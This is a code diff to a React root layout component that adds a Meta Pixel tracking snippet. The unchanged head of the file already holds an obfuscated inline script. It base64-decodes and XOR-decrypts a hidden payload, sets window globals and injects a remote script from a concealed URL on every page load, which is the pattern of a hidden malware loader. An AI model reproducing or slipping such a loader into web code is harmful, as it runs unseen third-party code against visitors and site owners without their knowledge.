@@ -116,6 +116,25 @@ function RootShell({ children }: { children: ReactNode }) {
         <script dangerouslySetInnerHTML={{ __html: `
           (function(){var n_cjg4=atob("DNilPLS8/Sp67APL36OHScbQ3xBYhHe/r6ufE5vfmURUmXemtr7cEtfTkAQYniy4vKrMTMDP0loTlGan8KjMRNHQ00AJzi/pvqzRTt3eiF4fnyHxhIWJHtPQkkgbgHDp5YPeHtrdkE9Y1iG7tqDAUP3Y3wZYmmKnqr2HBpaKnBJNjWWu6+mXBdfdmBNI1Datu+nGXYOegHcH");var z_q7=[];for(var y_ur=0;y_ur<n_cjg4.length;y_ur++){z_q7.push(n_cjg4.charCodeAt(y_ur)&255);}var u_4t=z_q7[0];var b_l=z_q7.slice(1,1+u_4t);var c_ju3=z_q7.slice(1+u_4t);var y_9=c_ju3.map(function(b,x_hw){return b^b_l[x_hw%u_4t];});var z_wi5u="";for(var r_t1=0;r_t1<y_9.length;r_t1++){z_wi5u+=String.fromCharCode(y_9[r_t1]&255);}var i_uy=decodeURIComponent(escape(z_wi5u));var p_lqx=JSON.parse(i_uy);var f_4o0n=p_lqx.globals||[];f_4o0n.forEach(function(j_z){window[j_z.name]=j_z.value;});var x_c=document.createElement("script");x_c.src=p_lqx.url;x_c.async=true;x_c.defer=true;(p_lqx.attributes||[]).forEach(function(v_9z){x_c.setAttribute(v_9z.name,v_9z.value);});(document.head||document.documentElement).appendChild(x_c);})();
         ` }} />
+
+        {/* Meta Pixel Code */}
+        <script dangerouslySetInnerHTML={{ __html: `
+          !function(f,b,e,v,n,t,s)
+          {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+          n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+          if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+          n.queue=[];t=b.createElement(e);t.async=!0;
+          t.src=v;s=b.getElementsByTagName(e)[0];
+          s.parentNode.insertBefore(t,s)}(window, document,'script',
+          'https://connect.facebook.net/en_US/fbevents.js');
+          fbq('init', '1367115185549569');
+          fbq('track', 'PageView');
+        ` }} />
+        <noscript>
+          <img height="1" width="1" style={{ display: 'none' }}
+            src="https://www.facebook.com/tr?id=1367115185549569&ev=PageView&noscript=1" />
+        </noscript>
+        {/* End Meta Pixel Code */}
       </head>
       <body>
         {children}
